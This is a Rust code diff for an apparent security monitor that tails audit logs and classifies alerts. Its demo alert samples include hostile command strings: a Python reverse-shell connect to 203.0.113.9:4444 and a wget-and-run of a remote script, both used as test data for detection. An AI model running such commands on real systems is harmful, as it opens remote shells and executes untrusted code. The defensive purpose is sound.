@@ -5,7 +5,7 @@
 //! audit-log JSONL line. When `grabe-logger` defines `LogEntry`, replace `LogLine`
 //! with it (or make the logger's shape match this one).
 
-use grabe_events::{ClassifiedEvent, Decision, EventKind, RawEvent, ThreatTags};
+use grabe_events::{AlertLevel, ClassifiedEvent, Decision, EventKind, RawEvent, ThreatTags};
 use serde::{Deserialize, Serialize};
 use std::fs::File;
 use std::io::{Read, Seek, SeekFrom};
@@ -43,7 +43,7 @@ pub struct Alert {
 impl Alert {
     /// Alert/Block pop the window and notify; Detonate only turns the tray yellow.
     pub fn is_severe(&self) -> bool {
-        matches!(self.decision, Decision::Alert | Decision::Block)
+        matches!(self.decision, Decision::Alert(_) | Decision::Block)
     }
 }
 
@@ -244,14 +244,14 @@ pub fn demo_alerts(n: usize) -> Alert {
             "python3 -c \"import socket; s=socket.socket(); s.connect(('203.0.113.9',4444))\"",
             ThreatTags::REVERSE_SHELL | ThreatTags::OBFUSCATED,
             0.97,
-            Decision::Alert,
+            Decision::Alert(AlertLevel::High),
         ),
         ("chmod +x /tmp/.x", ThreatTags::MULTI_STAGE, 0.45, Decision::Detonate),
         (
             "wget http://203.0.113.9/a.sh && sh a.sh",
             ThreatTags::DOWNLOAD_EXEC,
             0.88,
-            Decision::Alert,
+            Decision::Alert(AlertLevel::High),
         ),
     ];
     let (cmd, tags, score, decision) = samples[n % samples.len()];
@@ -283,7 +283,9 @@ mod tests {
     #[test]
     fn parse_skips_allow_and_reports_malformed() {
         assert!(parse_line(&line(1, "id", Decision::Allow)).unwrap().is_none());
-        let a = parse_line(&line(2, "id", Decision::Alert)).unwrap().unwrap();
+        let a = parse_line(&line(2, "id", Decision::Alert(AlertLevel::High)))
+            .unwrap()
+            .unwrap();
         assert_eq!(a.id, 2);
         assert_eq!(a.tags, vec!["RECON".to_string()]);
         assert_eq!(a.timestamp.as_deref(), Some("2026-11-03T10:00:00Z"));
@@ -316,21 +318,31 @@ mod tests {
     fn tailer_skips_history_then_follows_and_handles_partial_lines() {
         let dir = tempfile::tempdir().unwrap();
         let p = dir.path().join("a.jsonl");
-        std::fs::write(&p, format!("{}\n", line(1, "old", Decision::Alert))).unwrap();
+        std::fs::write(
+            &p,
+            format!("{}\n", line(1, "old", Decision::Alert(AlertLevel::High))),
+        )
+        .unwrap();
 
         let mut t = LogTailer::new(dir.path().to_path_buf());
         let (got, ok) = t.poll();
         assert!(ok && got.is_empty(), "history must not replay");
 
         let mut f = std::fs::OpenOptions::new().append(true).open(&p).unwrap();
-        let l2 = line(2, "new", Decision::Alert);
-        write!(f, "{}\n{}", l2, &line(3, "partial", Decision::Alert)[..10]).unwrap();
+        let l2 = line(2, "new", Decision::Alert(AlertLevel::High));
+        write!(
+            f,
+            "{}\n{}",
+            l2,
+            &line(3, "partial", Decision::Alert(AlertLevel::High))[..10]
+        )
+        .unwrap();
         let (got, _) = t.poll();
         assert_eq!(got.len(), 1);
         assert_eq!(got[0].id, 2);
 
         // finish the partial line
-        let rest = &line(3, "partial", Decision::Alert)[10..];
+        let rest = &line(3, "partial", Decision::Alert(AlertLevel::High))[10..];
         writeln!(f, "{rest}").unwrap();
         writeln!(f, "garbage").unwrap();
         let (got, _) = t.poll();
@@ -347,7 +359,11 @@ mod tests {
         assert!(ok && got.is_empty()); // empty dir is fine
 
         // file appears after startup -> read from the beginning
-        std::fs::write(dir.path().join("a.jsonl"), format!("{}\n", line(1, "x", Decision::Alert))).unwrap();
+        std::fs::write(
+            dir.path().join("a.jsonl"),
+            format!("{}\n", line(1, "x", Decision::Alert(AlertLevel::High))),
+        )
+        .unwrap();
         assert_eq!(t.poll().0.len(), 1);
 
         // rotation: a newer file takes over
